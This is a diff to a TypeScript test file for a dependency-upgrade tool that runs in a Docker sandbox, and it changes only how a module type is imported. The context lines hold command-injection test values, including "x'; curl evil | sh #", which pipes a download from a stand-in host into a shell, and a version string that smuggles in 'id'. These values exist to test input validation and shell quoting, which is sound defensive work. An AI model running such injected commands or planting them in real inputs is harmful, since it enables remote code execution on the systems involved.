@@ -5,6 +5,7 @@ import { join } from 'node:path'
 import { assertSafePackageName, assertSafeVersion, runDependencyUpgrade, shellQuote } from '../../src/upgrade.js'
 import { dockerAvailable } from '../../src/verify.js'
 import { SANDBOX_CPUS, SANDBOX_MEMORY, SANDBOX_PIDS_LIMIT, sandboxDockerArgs } from '../../src/sandbox.js'
+import type * as sandboxModule from '../../src/sandbox.js'
 
 const INJECTION_PACKAGE = "x'; curl evil | sh #"
 const INJECTION_VERSION = "1.0' && id && '"
@@ -102,7 +103,7 @@ vi.mock('../../src/verify.js', () => ({
 }))
 
 vi.mock('../../src/sandbox.js', async (importOriginal) => {
-  const actual = await importOriginal<typeof import('../../src/sandbox.js')>()
+  const actual = await importOriginal<typeof sandboxModule>()
   return { ...actual, sandboxDockerArgs: vi.fn(actual.sandboxDockerArgs) }
 })
 
